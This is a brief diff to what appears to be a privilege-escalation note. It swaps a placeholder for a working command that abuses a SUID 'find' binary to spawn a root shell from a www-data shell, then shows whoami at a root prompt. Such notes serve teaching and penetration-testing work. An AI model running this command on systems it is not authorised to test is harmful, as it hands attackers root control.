@@ -19,7 +19,7 @@ command output:
 
 NO OUTPUT! SHELL SHOULD TURN ROOT:
 ```bash
-normalwww-datashell:/$ exploit/abuse cmd      <-- shell change
+normalwww-datashell:/$ find . -exec /bin/sh -p \; -quit      <-- shell change
 
 rootshell# whoami             <-- shell change
 
